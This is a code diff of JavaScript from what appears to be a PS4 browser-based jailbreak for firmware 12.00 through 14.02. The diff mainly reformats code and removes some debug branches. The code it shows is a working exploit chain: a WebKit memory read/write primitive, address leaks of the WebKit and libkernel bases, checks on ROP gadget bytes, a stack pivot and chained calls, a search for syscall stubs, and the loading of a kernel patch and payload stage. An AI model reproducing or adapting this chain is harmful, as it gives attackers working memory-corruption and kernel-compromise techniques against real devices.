-        mark(
-          "NONPS4-OFFSETS",
-          "supported=" + Object.keys(PS4).join(","),
-        );
-      } catch (e) {
-        mark("NONPS4-OFFSETS", "error=" + String(e));
-      }
-
-      try {
-        const off14 = PS4["14.00"];
-
-        if (off14) {
-          mark(
-            "NONPS4-14",
-            "present " +
-            "webkit=" + off14.wk_expm1_builtin +
-            " poprdi=0x" + off14.wk_POP_RDI_RET.toString(16) +
-            " poprsi=0x" + off14.wk_POP_RSI_RET.toString(16) +
-            " poprdx=0x" + off14.wk_POP_RDX_RET.toString(16),
-          );
-        } else {
-          mark("NONPS4-14", "entry=missing");
-        }
-      } catch (e) {
-        mark("NONPS4-14", "error=" + String(e));
-      }
-
-      try {
-        const info = globalThis.__CORE_MEM_INFO;
-
-        if (info) {
-          mark(
-            "NONPS4-CORE",
-            "hx1400=" + info.hx1400 +
-            " memLevel=" + info.memLevel +
-            " slots=" + info.slots +
-            " drain=" + info.drainCount +
-            " est=" + info.estimatedBytes,
-          );
-        } else {
-          mark("NONPS4-CORE", "info=missing");
-        }
-      } catch (e) {
-        mark("NONPS4-CORE", "error=" + String(e));
-      }
-
+      mark("NONPS4-DEBUG", "ua=" + (navigator.userAgent || "unknown"));
       return;
     }
 
-    const SUPPORTED = ["14.02", "14.00", "13.52", "13.50", "13.04", "13.02",
-                   "13.00", "12.52", "12.50", "12.02", "12.00"];
+    const fwKey = key || "unknown";
+    const SUPPORTED = [
+      "14.02", "14.00", "13.52", "13.50", "13.04", "13.02",
+      "13.00", "12.52", "12.50", "12.02", "12.00",
+    ];
     if (params.get("afterglow") && SUPPORTED.indexOf(fwKey) < 0) {
-      mark("FW-UNSUPPORTED", fwKey + " -- this build has a kernel stage for "
-           + SUPPORTED.join(", ") + " only");
-      state("firmware " + fwKey + " is not supported", "fail");
-      showNotice(
-        "This build has a kernel stage for firmware " + SUPPORTED.join(", ") +
-        " only. Detected " + fwKey + " - nothing was run.",
-      );
-      if (fwKey === "14.04") {
-        triggerSpgmPlayOverlay("14.04", "Firmware 14.04 is not compatible on this setup.");
-      }
+      mark("FW-UNSUPPORTED", fwKey);
+      state("apm", "fail");
+      showNotice("This build has a kernel stage for firmware " + SUPPORTED.join(", ") + " only. Detected " + fwKey + ".");
       endWatchdog();
       return;
     }
 
     const ATTEMPTS = Math.max(1, parseInt(params.get("attempts") || "8", 10) || 8);
-
     const PRIMITIVE_ONLY = params.get("stop") === "primitive";
 
     if (PRIMITIVE_ONLY) {
-      state("testing WebKit primitive...", "warn");
-
-      await new Promise(function (resolve) {
-        setTimeout(resolve, 0);
-      });
+      state("Attempt 1/" + ATTEMPTS + " (testing WebKit primitive...)", "warn");
+      await new Promise((resolve) => setTimeout(resolve, 0));
 
       const PRIMITIVE_LOUD = /FAIL|ERROR|THREW|RETRY|ABORT|PASS/i;
-
       const carrier = await establishPrimitive({
         maxAttempts: ATTEMPTS,
-        onEvent: function (tag, detail, attempt) {
-          const writer = PRIMITIVE_LOUD.test(tag) ? mark : trace;
-
-          writer(
-            tag,
-            (attempt != null ? "[" + attempt + "] " : "") +
-              (detail || ""),
-          );
+        onEvent(tag, detail, attempt) {
+          const attNum = attempt || 1;
+          if (tag === "ATTEMPT-START") {
+            state("Attempt " + attNum + "/" + ATTEMPTS, "warn");
+            mark("ATTEMPT", attNum + "/" + ATTEMPTS + "  " + (detail || ""));
+            return;
+          }
+          (PRIMITIVE_LOUD.test(tag) ? mark : trace)(tag, "[" + attNum + "] " + (detail || ""));
         },
       });
 
       installWindowP(carrier, { promote: false });
-
       const pp = window.p;
-
       const cell = pp.leakval(Math.expm1);
-
-      const nativeFn = pp.read8(
-        pp.read8(cell.add32(0x18)).add32(
-          off.wk_JSFunction_m_function,
-        ),
-      );
-
-      const webkitBase = nativeFn.sub32(
-        off.wk_expm1_builtin,
-      );
-
-      const aligned = function (value) {
-        return value.hi > 0 && (value.low & 0x3fff) === 0;
-      };
-
+      const nativeFn = pp.read8(pp.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function));
+      const webkitBase = nativeFn.sub32(off.wk_expm1_builtin);
+      const aligned = (value) => value.hi > 0 && (value.low & 0x3fff) === 0;
       const primitiveOk = aligned(webkitBase);
 
-      try {
-        const errorFn = pp.read8(
-          webkitBase.add32(off.wk___imp___error),
-        );
-
-        const libkernelBase = errorFn.sub32(
-          off.k__error,
-        );
-
-        mark(
-          "BASES",
-          "webkit=" + webkitBase +
-          " libkernel=" + libkernelBase,
-        );
-      } catch (baseError) {
-        mark(
-          "BASES",
-          "webkit=" + webkitBase +
-          " libkernel=unresolved",
-        );
-      }
-
-      mark(
-        "PRIMITIVE-ONLY",
-        primitiveOk ? "PASS" : "FAIL",
-      );
-
-      finishUI(primitiveOk, false, fwKey);
+      mark("PRIMITIVE-ONLY", primitiveOk ? "PASS" : "FAIL");
+      finishUI(primitiveOk);
       return;
     }
 
     const DO_PATCH = params.get("patch") !== "0";
     const DO_PAYLOAD = params.get("payload") !== "0";
-
     const OWN_KERNEL_STAGE = !!params.get("afterglow");
     const NEED_K = OWN_KERNEL_STAGE ? [] : [
-      "k_idt_rsvd",
-      "k_oid_kern_file",
-      "k_oid_maxfilesperproc",
-      "k_oid_maxprocperuid",
-      "k_oid_maxfiles",
-      "k_arg1_maxfilesperproc",
-      "k_arg1_maxprocperuid",
-      "k_arg1_maxfiles",
-      "k_prison0",
-      "k_rootvnode",
+      "k_idt_rsvd", "k_oid_kern_file", "k_oid_maxfilesperproc", "k_oid_maxprocperuid",
+      "k_oid_maxfiles", "k_arg1_maxfilesperproc", "k_arg1_maxprocperuid", "k_arg1_maxfiles",
+      "k_prison0", "k_rootvnode",
     ];
     const missing = NEED_K.filter((k) => off[k] === undefined);
-    if (
-      !check(
-        "kernel-table-present",
-        missing.length === 0 || PROBE_MODE,
-        "fw=" +
-          fwKey +
-          " missing=[" +
-          missing.join(",") +
-          "]" +
-          " -- dump this firmware with kdump5.html and derive its table" +
-          " with tools/kderive.py; stage=pre_primitive",
-      )
-    )
+    if (!check("kernel-table-present", missing.length === 0 || PROBE_MODE, "fw=" + fwKey + " missing=[" + missing.join(",") + "]")) {
+      finishUI(false, false);
       return;
+    }
 
-    const KPATCH_FILE = OWN_KERNEL_STAGE
-      ? "patchset-<fw>.bin (afterglow)"
-      : "patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
-    const PAYLOAD_FILE = OWN_KERNEL_STAGE
-      ? "hen.bin|goldhen.bin (per ?mode)"
-      : off.payload || "payload.bin";
-    const needPatch = OWN_KERNEL_STAGE ? [] : ["k_sysent_661", "k_jmp_rsi"].filter(
-      (k) => off[k] === undefined,
-    );
-    if (
-      !check(
-        "kpatch-table-present",
-        !DO_PATCH || PROBE_MODE || needPatch.length === 0,
-        "missing=[" +
-          needPatch.join(",") +
-          "] blob=" +
-          KPATCH_FILE +
-          " -- build it from patches/<fw>.c, see patches/1300.c",
-      )
-    )
+    const KPATCH_FILE = OWN_KERNEL_STAGE ? "patchset-<fw>.bin (afterglow)" : "patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
+    const PAYLOAD_FILE = OWN_KERNEL_STAGE ? "hen.bin|goldhen.bin (per ?mode)" : off.payload || "payload.bin";
+    const needPatch = OWN_KERNEL_STAGE ? [] : ["k_sysent_661", "k_jmp_rsi"].filter((k) => off[k] === undefined);
+    if (!check("kpatch-table-present", !DO_PATCH || PROBE_MODE || needPatch.length === 0, "missing=[" + needPatch.join(",") + "]")) {
+      finishUI(false, false);
       return;
-    const needPl = OWN_KERNEL_STAGE ? [] : ["wk___imp_pthread_create", "k_pthread_create"].filter(
-      (k) => off[k] === undefined,
-    );
-    if (
-      !check(
-        "payload-table-present",
-        !DO_PAYLOAD || PROBE_MODE || needPl.length === 0,
-        "missing=[" + needPl.join(",") + "] payload=" + PAYLOAD_FILE,
-      )
-    )
+    }
+    const needPl = OWN_KERNEL_STAGE ? [] : ["wk___imp_pthread_create", "k_pthread_create"].filter((k) => off[k] === undefined);
+    if (!check("payload-table-present", !DO_PAYLOAD || PROBE_MODE || needPl.length === 0, "missing=[" + needPl.join(",") + "]")) {
+      finishUI(false, false);
       return;
-    mark("FW-STATUS", off.fw_status || "none");
-    mark(
-      "FW-KTABLE",
-      "idt_rsvd=" +
-        (
-          off.k_idt_rsvd === undefined
-            ? "undefined"
-            : "0x" + off.k_idt_rsvd.toString(16)
-        ) +
-      " prison0=" +
-        (
-          off.k_prison0 === undefined
-            ? "undefined"
-            : "0x" + off.k_prison0.toString(16)
-        ) +
-      " rootvnode=" +
-        (
-          off.k_rootvnode === undefined
-            ? "undefined"
-            : "0x" + off.k_rootvnode.toString(16)
-        ) +
-      " kpatch=" +
-        KPATCH_FILE +
-      " payload=" +
-        PAYLOAD_FILE +
-      " src=ps4_offsets.js",
-    );
+    }
 
-    state("running the primitive...", "warn");
+    state("Attempt 1/" + ATTEMPTS + " (running the primitive...)", "warn");
     await new Promise((r) => setTimeout(r, 0));
 
     const PRIMITIVE_LOUD = /FAIL|ERROR|THREW|RETRY|ABORT|PASS/i;
     const carrier = await establishPrimitive({
       maxAttempts: ATTEMPTS,
-      onEvent: (t, d, a) =>
-        (PRIMITIVE_LOUD.test(t) ? mark : trace)(
-          t,
-          (a != null ? "[" + a + "] " : "") + (d || ""),
-        ),
+      onEvent(t, d, a) {
+        const attNum = a || 1;
+        if (t === "ATTEMPT-START") {
+          state("Attempt " + attNum + "/" + ATTEMPTS, "warn");
+          mark("ATTEMPT", attNum + "/" + ATTEMPTS + "  " + (d || ""));
+          return;
+        }
+        (PRIMITIVE_LOUD.test(t) ? mark : trace)(t, "[" + attNum + "] " + (d || ""));
+      },
     });
+
     installWindowP(carrier, { promote: false });
     if (!window.p) throw new Error("window.p was not installed");
     p = window.p;
-    mark(
-      "PAIR-STATUS",
-      "state=" +
-        pairStatus.state +
-        " promoted=" +
-        pairStatus.promoted,
-    );
+    mark("PAIR-STATUS", "state=" + pairStatus.state + " promoted=" + pairStatus.promoted);
     mark("PRIMITIVE-OK", "");
 
     const cell = p.leakval(Math.expm1);
-    const nativeFn = p.read8(
-      p.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function),
-    );
+    const nativeFn = p.read8(p.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function));
     const webkitBase = nativeFn.sub32(off.wk_expm1_builtin);
     const errorFn = p.read8(webkitBase.add32(off.wk___imp___error));
     let libkernelBase = errorFn.sub32(off.k__error);
 
     if (OWN_KERNEL_STAGE || PROBE_MODE) {
-      const libkernelAdjust =
-        libkernelBase.low & 0x3fff;
-
+      const libkernelAdjust = libkernelBase.low & 0x3fff;
       if (libkernelAdjust !== 0) {
-        libkernelBase =
-          libkernelBase.sub32(
-            libkernelAdjust,
-          );
-
-        mark(
-          "HX1400-LIBKERNEL-ALIGN",
-          "adjust=0x" +
-          libkernelAdjust.toString(16) +
-          " base=" +
-          libkernelBase,
-        );
+        libkernelBase = libkernelBase.sub32(libkernelAdjust);
+        mark("HX1400-LIBKERNEL-ALIGN", "adjust=0x" + libkernelAdjust.toString(16) + " base=" + libkernelBase);
       }
     }
 
     mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase);
     const aligned = (v) => v.hi > 0 && (v.low & 0x3fff) === 0;
-    if (
-      !check(
-        "module-bases-0x4000-aligned",
-        aligned(webkitBase) && aligned(libkernelBase),
-        "",
-      )
-    )
+    if (!check("module-bases-0x4000-aligned", aligned(webkitBase) && aligned(libkernelBase), "")) {
+      finishUI(false, false);
       return;
+    }
 
     const G = {};
     const GAD = [
@@ -1681,20 +1167,12 @@ let mainMf = null,
       ["POP_R9_RET", off.wk_POP_R9_RET, [null, 0x59, 0xc3]],
       ["POP_RAX_RET", off.wk_POP_RAX_RET, [0x58, 0xc3]],
       ["LEAVE_RET", off.wk_LEAVE_RET, [0xc9, 0xc3]],
-      [
-        "MOV_RDI_RAX_RET",
-        off.wk_MOV_QWORD_PTR_RDI_RAX_RET,
-        [0x48, 0x89, 0x07, 0xc3],
-      ],
+      ["MOV_RDI_RAX_RET", off.wk_MOV_QWORD_PTR_RDI_RAX_RET, [0x48, 0x89, 0x07, 0xc3]],
       ["G0", off.wk_MOV_RDI_RSI_30_CALL, [0x48, 0x8b, 0x7e, 0x30]],
       ["G1", off.wk_POP_RAX_MOV_RAX_JMP_18, [0x58, 0x48, 0x8b, 0x07]],
       ["G2", off.wk_PUSH_RBP_MOV_RBP_RSP_10, [0x55, 0x48, 0x89, 0xe5]],
       ["G3", off.wk_MOV_RDI_RAX_8_CALL_20, [0x48, 0x8b, 0x78, 0x08]],
-      [
-        "G4",
-        off.wk_MOV_RDX_RAX_18_CALL_10,
-        [0x48, 0x8b, 0x50, off.pivot_view_sp],
-      ],
+      ["G4", off.wk_MOV_RDX_RAX_18_CALL_10, [0x48, 0x8b, 0x50, off.pivot_view_sp]],
       ["G5", off.wk_PUSH_RDX_POP_RSP_RET, [0x52, 0x5c, 0xc3]],
     ];
     let gated = 0;
@@ -1711,43 +1189,35 @@ let mainMf = null,
       if (good) {
         G[nm] = a;
         gated++;
-      } else mark("GADGET-BAD", nm);
+      } else {
+        mark("GADGET-BAD", nm);
+      }
     }
-    if (
-      !check(
-        "gadget-table-fits-module",
-        gated === GAD.length,
-        gated + "/" + GAD.length,
-      )
-    )
+    if (!check("gadget-table-fits-module", gated === GAD.length, gated + "/" + GAD.length)) {
+      finishUI(false, false);
       return;
+    }
+
     const argGadget = [
-      G.POP_RDI_RET,
-      G.POP_RSI_RET,
-      G.POP_RDX_RET,
-      G.POP_RCX_RET,
-      G.POP_R8_RET,
-      G.POP_R9_RET,
+      G.POP_RDI_RET, G.POP_RSI_RET, G.POP_RDX_RET,
+      G.POP_RCX_RET, G.POP_R8_RET, G.POP_R9_RET,
     ];
 
     const stubAddr = new Map();
     let seeded = 0;
     if (off.k_stubs) {
       for (const numStr in off.k_stubs) {
-        const num = +numStr,
-          o = off.k_stubs[numStr];
+        const num = +numStr;
+        const o = off.k_stubs[numStr];
         const v = p.read8(libkernelBase.add32(o));
         if ((v.low & 0x00ffffff) !== 0xc0c748 || v.hi >>> 24 !== 0x49) continue;
-        if (((v.low >>> 24) | ((v.hi & 0x00ffffff) << 8)) >>> 0 !== num)
-          continue;
+        if (((v.low >>> 24) | ((v.hi & 0x00ffffff) << 8)) >>> 0 !== num) continue;
         stubAddr.set(num, libkernelBase.add32(o));
         seeded++;
       }
     }
     const need = new Set(
-      Object.keys(SYS)
-        .map((k) => SYS[k])
-        .filter((n) => !stubAddr.has(n)),
+      Object.keys(SYS).map((k) => SYS[k]).filter((n) => !stubAddr.has(n)),
     );
     let scanned = 0;
     for (let o = 0; o < off.k_scan_stage1 && need.size; o += 16) {
@@ -1761,17 +1231,18 @@ let mainMf = null,
     }
     mark("STUBS", "seeded=" + seeded + " scanned=" + scanned);
     const miss = Object.keys(SYS).filter((k) => !stubAddr.has(SYS[k]));
-    if (!check("syscall-page-needs-stub", miss.length === 0, miss.join(",")))
+    if (!check("syscall-page-needs-stub", miss.length === 0, miss.join(","))) {
+      finishUI(false, false);
       return;
+    }
 
     function bufAddr(ab) {
       const c = p.leakval(ab);
       return p.read8(
-        p
-          .read8(c.add32(off.wk_ArrayBuffer_m_impl))
-          .add32(off.wk_ArrayBuffer_m_contents_m_data),
+        p.read8(c.add32(off.wk_ArrayBuffer_m_impl)).add32(off.wk_ArrayBuffer_m_contents_m_data),
       );
     }
+
     function put(dv, at, v) {
       if (typeof v === "number") {
         dv.setUint32(at, v >>> 0, true);
@@ -1781,6 +1252,7 @@ let mainMf = null,
         dv.setUint32(at + 4, v.hi >>> 0, true);
       }
     }
+
     const PB_SIZE = Math.max(0x28, (off.pivot_view_sp + 8 + 0xf) & ~0xf);
     function makeCtx() {
       const sb = new ArrayBuffer(0x20),
@@ -1796,14 +1268,7 @@ let mainMf = null,
         stackU8: new Uint8Array(kb),
         frameU8: new Uint8Array(fb),
       };
-      keepAlive.push(
-        c.storeDv,
-        c.pivotDv,
-        c.stackDv,
-        c.frameDv,
-        c.stackU8,
-        c.frameU8,
-      );
+      keepAlive.push(c.storeDv, c.pivotDv, c.stackDv, c.frameDv, c.stackU8, c.frameU8);
       c.S = bufAddr(sb);
       c.P = bufAddr(pb);
       c.K = bufAddr(kb);
@@ -1817,6 +1282,7 @@ let mainMf = null,
       put(c.pivotDv, 0x20, G.G4);
       return c;
     }
+
     function layout(c, target, args) {
       c.stackU8.fill(0);
       c.frameU8.fill(0);
@@ -1835,10 +1301,10 @@ let mainMf = null,
       insts.push(G.LEAVE_RET);
       let at = 0x2000 - 8 * insts.length;
       if (((c.K.low + at + 8 * targetIdx) & 0xf) !== 0) at -= 8;
-      for (let i = 0; i < insts.length; ++i)
-        put(c.stackDv, at + 8 * i, insts[i]);
+      for (let i = 0; i < insts.length; ++i) put(c.stackDv, at + 8 * i, insts[i]);
       put(c.pivotDv, off.pivot_view_sp, c.K.add32(at));
     }
+
     const M = makeCtx();
     mainMf = p.read8(cell.add32(0x18)).add32(off.wk_JSFunction_m_function);
     mainOrig = p.read8(mainMf);
@@ -1847,6 +1313,7 @@ let mainMf = null,
     const pivotCell = p.leakval(pivotObj);
     p.write8(mainMf, G.G0);
     mainArmed = true;
+
     function callAddr(target, args) {
       layout(M, target, args);
       const saved = p.read8(pivotCell);
@@ -1859,12 +1326,16 @@ let mainMf = null,
         i32: M.frameDv.getUint32(0, true) | 0,
       };
     }
+
     function prepareMany(calls) {
       const c = M, RET = G.POP_RDI_RET.add32(1);
       const insts = [];
       for (let k = 0; k < calls.length; ++k) {
         const args = calls[k][1];
-        for (let i = 0; i < args.length; ++i) { insts.push(argGadget[i]); insts.push(args[i]); }
+        for (let i = 0; i < args.length; ++i) {
+          insts.push(argGadget[i]);
+          insts.push(args[i]);
+        }
         insts.push(calls[k][0]);
         if ((args.length * 2 + 1) % 2 === 1) insts.push(RET);
       }
@@ -1881,7 +1352,7 @@ let mainMf = null,
       const bdv = new DataView(bytes.buffer);
       for (let i = 0; i < insts.length; ++i) put(bdv, 8 * i, insts[i]);
       keepAlive.push(bytes, bdv);
-      return { bytes: bytes, at: at, sp: c.K.add32(at) };
+      return { bytes, at, sp: c.K.add32(at) };
     }
 
     function runPrepared(prep) {
@@ -1899,7 +1370,7 @@ let mainMf = null,
         i32: M.frameDv.getUint32(0, true) | 0,
       };
     }
-    const sc = (num, ...a) => callAddr(stubAddr.get(num), a);
+
     function errno() {
       const r = callAddr(errorFn, []);
       const a = new int64(r.lo, r.hi);
@@ -1911,11 +1382,11 @@ let mainMf = null,
       try {
         const ag = await import("./afterglow.js");
         const agCtx = {
-          p: p, callAddr: callAddr, bufAddr: bufAddr, errno: errno,
-          params: params, keepAlive: keepAlive, mark: mark, state: state,
-          libkernelBase: libkernelBase, webkitBase: webkitBase,
-          stubAddr: stubAddr, off: off, fw: fwKey,
-          prepareMany: prepareMany, runPrepared: runPrepared,
+          p, callAddr, bufAddr, errno,
+          params, keepAlive, mark, state,
+          libkernelBase, webkitBase,
+          stubAddr, off, fw: fwKey,
+          prepareMany, runPrepared,
         };
         if (params.get("afterglow") === "probe") {
           const probed = ag.probeAfterglow(agCtx);
@@ -1925,26 +1396,20 @@ let mainMf = null,
           agOk = !!(await ag.runAfterglow(agCtx));
         }
       } catch (agError) {
-        mark("SPGM-FAIL", agError && agError.message ? agError.message : String(agError));
+        mark("AG-FAIL", agError && agError.message ? agError.message : String(agError));
       }
-      finishUI(agOk, agRan, fwKey);
-      try {
-        history.replaceState(null, "", "index.html");
-      } catch (e) {}
+      finishUI(agOk, agRan);
+      try { history.replaceState(null, "", "index.html"); } catch (e) {}
       return;
     }
-    mark("JB-END", "SPGM kernel stage required -- nothing runs here");
+
+    mark("JB-END", "afterglow is the kernel stage -- without afterglow= nothing runs here");
     try { if (mainArmed && mainMf && mainOrig && p) { p.write8(mainMf, mainOrig); mainArmed = false; } } catch (e) {}
-    try { finishUI(false, false, fwKey); } catch (e) {}
+    try { finishUI(false); } catch (e) {}
   } catch (eOuter) {
     try { mark("JB-THREW", (eOuter && eOuter.message) || String(eOuter)); } catch (e) {}
     endWatchdog();
-    if (fwKey === "14.04") {
-      triggerSpgmPlayOverlay("14.04", (eOuter && eOuter.message) || "Firmware 14.04 incompatible.");
-    }
+    state("apm", "fail");
     showRetry();
   }
 })();
-
-export { int64, installWindowP, pairStatus };
-//#endregion
